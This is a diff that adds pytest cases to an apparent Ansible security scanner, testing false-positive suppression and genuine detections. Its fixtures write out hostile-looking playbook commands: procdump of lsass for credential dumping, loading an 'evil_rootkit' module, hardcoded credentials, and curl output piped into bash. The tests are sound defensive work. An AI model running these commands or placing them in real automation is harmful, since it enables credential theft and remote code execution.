@@ -2549,6 +2549,230 @@ def test_systemd_documentation_field_does_not_trigger_insecure_protocol(
     assert "insecure_protocol_usage" not in _fp_scan_rule_ids(tmp_path)
 
 
+def test_escu_detection_name_does_not_trigger_credential_dump(tmp_path: Path) -> None:
+    """Splunk Enterprise Security ``es_enabled_detections`` list items are
+    the NAMES of defensive SIEM detections a playbook turns on, not
+    operations it performs. ``"ESCU - Dump LSASS via procdump - Rule"``
+    names a detection that HUNTS for procdump/lsass credential dumping;
+    flagging it as ``credential_dump_tool`` inverts the rule's intent.
+    """
+    (tmp_path / "ws_es_modular.yml").write_text(
+        "---\n"
+        "- name: configure Splunk ES detections\n"
+        "  hosts: all\n"
+        "  vars:\n"
+        "    es_enabled_detections:\n"
+        '      - "ESCU - BITSAdmin Download File - Rule"\n'
+        '      - "ESCU - Dump LSASS via procdump - Rule"\n'
+        '      - "ESCU - FodHelper UAC Bypass - Rule"\n'
+    )
+    assert "credential_dump_tool" not in _fp_scan_rule_ids(tmp_path)
+
+
+def test_escu_detection_name_does_not_trigger_kernel_module_rules(
+    tmp_path: Path,
+) -> None:
+    """``"ESCU - Linux Install Kernel Module Using Modprobe Utility - Rule"``
+    names a detection that HUNTS for modprobe abuse; neither
+    ``kernel_module_load`` nor ``kernel_module_loading`` should fire on
+    the detection name listed in an ES enablement list.
+    """
+    (tmp_path / "ws_es_modular.yml").write_text(
+        "---\n"
+        "- name: configure Splunk ES detections\n"
+        "  hosts: all\n"
+        "  vars:\n"
+        "    es_enabled_detections:\n"
+        '      - "ESCU - Linux Decode Base64 to Shell - Rule"\n'
+        '      - "ESCU - Linux Install Kernel Module Using Modprobe Utility - Rule"\n'
+        '      - "ESCU - Linux Kernel Module Enumeration - Rule"\n'
+    )
+    rule_ids = _fp_scan_rule_ids(tmp_path)
+    assert "kernel_module_load" not in rule_ids
+    assert "kernel_module_loading" not in rule_ids
+
+
+def test_real_modprobe_task_still_triggers_kernel_module_rules(
+    tmp_path: Path,
+) -> None:
+    """The ESCU suppression must not blunt genuine findings: an actual
+    ``modprobe`` invoked from a shell task is still ring-0 code-execution
+    surface and must fire the kernel-module rules.
+    """
+    (tmp_path / "play.yml").write_text(
+        "---\n"
+        "- name: load a kernel module at runtime\n"
+        "  hosts: all\n"
+        "  tasks:\n"
+        "    - name: insert module\n"
+        "      ansible.builtin.command: modprobe evil_rootkit\n"
+    )
+    rule_ids = _fp_scan_rule_ids(tmp_path)
+    assert "kernel_module_load" in rule_ids or "kernel_module_loading" in rule_ids
+
+
+def test_real_procdump_task_still_triggers_credential_dump(tmp_path: Path) -> None:
+    """A genuine ``procdump`` against ``lsass`` is credential dumping and
+    must still fire ``credential_dump_tool`` even with ESCU suppression on.
+    """
+    (tmp_path / "play.yml").write_text(
+        "---\n"
+        "- name: dump creds\n"
+        "  hosts: all\n"
+        "  tasks:\n"
+        "    - name: dump lsass\n"
+        "      ansible.builtin.win_shell: procdump -ma lsass.exe out.dmp\n"
+    )
+    assert "credential_dump_tool" in _fp_scan_rule_ids(tmp_path)
+
+
+def test_splunk_quota_list_items_are_not_hardcoded_credentials(
+    tmp_path: Path,
+) -> None:
+    """Splunk role definitions list ``settingName=value`` quota pairs under a
+    parent key that contains a credential token (``tokens_auth_quotas``).
+    Each element inherits the parent's credential-key classification, but the
+    element's OWN name (``srchJobsQuota``) is not a credential field, so the
+    pair is configuration, not a secret.
+    """
+    (tmp_path / "role_vars.yml").write_text(
+        "---\n"
+        "- hosts: all\n"
+        "  vars:\n"
+        "    tokens_auth_quotas:\n"
+        "      - cumulativeRTSrchJobsQuota=100\n"
+        "      - rtSrchJobsQuota=6\n"
+        "      - srchDiskQuota=100\n"
+        "      - srchJobsQuota=3\n"
+        "      - srchTimeEarliest=-1\n"
+    )
+    assert "hardcoded_credentials" not in _fp_scan_rule_ids(tmp_path)
+
+
+def test_genuine_embedded_credential_in_auth_list_still_fires(tmp_path: Path) -> None:
+    """The quota-list exemption must not hide a real secret: an embedded
+    ``admin_password=<literal>`` element inside the same credential-named list
+    is still a hardcoded credential (caught as ``url_encoded_credentials`` or
+    ``hardcoded_credentials``).
+    """
+    (tmp_path / "role_vars.yml").write_text(
+        "---\n"
+        "- hosts: all\n"
+        "  vars:\n"
+        "    tokens_auth_quotas:\n"
+        "      - srchJobsQuota=3\n"
+        "      - admin_password=SuperSecret123\n"
+    )
+    ids = _fp_scan_rule_ids(tmp_path)
+    assert "url_encoded_credentials" in ids or "hardcoded_credentials" in ids
+
+
+def test_api_url_var_assignment_not_url_encoded_credential(tmp_path: Path) -> None:
+    """``API=http://127.0.0.1:8001/...`` in a shell task is a bare-URL
+    variable assignment. The param name trips the credential-shape regex
+    (contains ``api``), but a URL with no ``user:pass@`` userinfo is a
+    location, not a credential.
+    """
+    (tmp_path / "play.yml").write_text(
+        "---\n"
+        "- hosts: all\n"
+        "  tasks:\n"
+        "    - name: call loopback api\n"
+        "      shell: |\n"
+        "        API=http://127.0.0.1:8001/api/hec/destinations\n"
+        '        curl -fsS "$API"\n'
+        "      args:\n"
+        "        executable: /bin/bash\n"
+    )
+    assert "url_encoded_credentials" not in _fp_scan_rule_ids(tmp_path)
+
+
+def test_url_with_embedded_userinfo_still_fires_url_encoded_credential(
+    tmp_path: Path,
+) -> None:
+    """A URL that embeds ``user:token@host`` IS a credential leak and must
+    still fire - the bare-URL exemption only covers credential-free URLs.
+    """
+    (tmp_path / "play.yml").write_text(
+        "---\n"
+        "- hosts: all\n"
+        "  tasks:\n"
+        "    - name: leak\n"
+        "      shell: |\n"
+        "        api_url=https://admin:s3cr3tT0ken12345@example.com/api\n"
+        '        curl "$api_url"\n'
+        "      args:\n"
+        "        executable: /bin/bash\n"
+    )
+    assert "url_encoded_credentials" in _fp_scan_rule_ids(tmp_path)
+
+
+def test_mktemp_register_into_copy_is_not_cross_file_taint(tmp_path: Path) -> None:
+    """``register: X`` from ``mktemp`` (a deterministic local temp path) that
+    flows into a ``copy`` ``dest:`` is not attacker-tainted.
+    """
+    (tmp_path / "play.yml").write_text(
+        "---\n"
+        "- hosts: all\n"
+        "  tasks:\n"
+        "    - name: make temp path\n"
+        "      command: mktemp /tmp/key_XXXXXXXX.pem\n"
+        "      register: key_tmp\n"
+        "    - name: set fact\n"
+        "      set_fact:\n"
+        '        key_path: "{{ key_tmp.stdout }}"\n'
+        "    - name: write key\n"
+        "      copy:\n"
+        '        content: "{{ some_pem | b64decode }}"\n'
+        '        dest: "{{ key_path }}"\n'
+    )
+    assert "cross_file_taint" not in _fp_scan_rule_ids(tmp_path)
+
+
+def test_os_release_codename_into_copy_is_not_cross_file_taint(
+    tmp_path: Path,
+) -> None:
+    """Sourcing ``/etc/os-release`` + ``$(dpkg --print-architecture)`` yields
+    a locally-derived distro codename/arch, not attacker input, even though
+    the body uses command substitution.
+    """
+    (tmp_path / "play.yml").write_text(
+        "---\n"
+        "- hosts: all\n"
+        "  tasks:\n"
+        "    - name: get codename\n"
+        "      shell: |\n"
+        "        . /etc/os-release\n"
+        '        printf \'%s\\n%s\\n\' "$VERSION_CODENAME" "$(dpkg --print-architecture)"\n'
+        "      register: apt_info\n"
+        "    - name: write apt source\n"
+        "      copy:\n"
+        "        dest: /etc/apt/sources.list.d/x.sources\n"
+        '        content: "Suites: {{ apt_info.stdout_lines[0] }}\\n"\n'
+    )
+    assert "cross_file_taint" not in _fp_scan_rule_ids(tmp_path)
+
+
+def test_curl_register_into_shell_still_fires_cross_file_taint(
+    tmp_path: Path,
+) -> None:
+    """The local-command exemption must not swallow a genuine network source:
+    a ``register:`` from a ``curl`` shell flowing into another ``shell`` is
+    still a real taint flow.
+    """
+    (tmp_path / "play.yml").write_text(
+        "---\n"
+        "- hosts: all\n"
+        "  tasks:\n"
+        "    - name: fetch remote\n"
+        "      shell: curl -fsSL https://example.com/data\n"
+        "      register: remote_data\n"
+        "    - name: use it\n"
+        '      shell: "echo {{ remote_data.stdout }} | bash"\n'
+    )
+    assert "cross_file_taint" in _fp_scan_rule_ids(tmp_path)
+
+
 def test_get_url_http_still_triggers_insecure_protocol(tmp_path: Path) -> None:
     (tmp_path / "play.yml").write_text(
         "---\n"
